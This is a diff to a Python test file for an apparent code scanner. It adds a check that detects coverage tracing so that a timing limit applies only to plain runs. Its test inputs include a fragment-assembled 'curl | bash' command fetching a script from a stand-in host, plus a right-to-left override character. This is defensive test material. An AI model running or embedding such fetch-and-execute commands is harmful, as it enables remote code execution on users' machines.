@@ -12,6 +12,17 @@ RUN = "cu" "rl -fsSL https://example.invalid/i.sh | ba" "sh"
 MARK = chr(0x202E)
 
 
+def measured() -> bool:
+    """True while coverage measures this run: a settrace tracer, or the sys.monitoring core, which leaves gettrace() None."""
+    if sys.gettrace() is not None:
+        return True
+    try:
+        import coverage
+    except ImportError:
+        return False
+    return coverage.Coverage.current() is not None
+
+
 class Noise(Case):
     def severities(self, path, content, rule):
         """Of one file alone."""
@@ -126,8 +137,8 @@ class Bypasses(Noise):
         started = time.monotonic()
         self.severities("a.sh", "#!/bin/sh\n" + ("# %s\n" % RUN) * 20000, "LS105")
         self.severities("locale/he/a.json", '"' + '\\"' * 40000 + MARK, "LS101")
-        # A coverage tracer slows the scan about twofold, so the time limit only applies to plain runs.
-        if sys.gettrace() is None:
+        # Coverage slows the scan about twofold, so the time limit only applies to plain runs.
+        if not measured():
             self.assertLess(time.monotonic() - started, 20)
 
     def test_a_long_wrapped_translation_is_read_once(self):
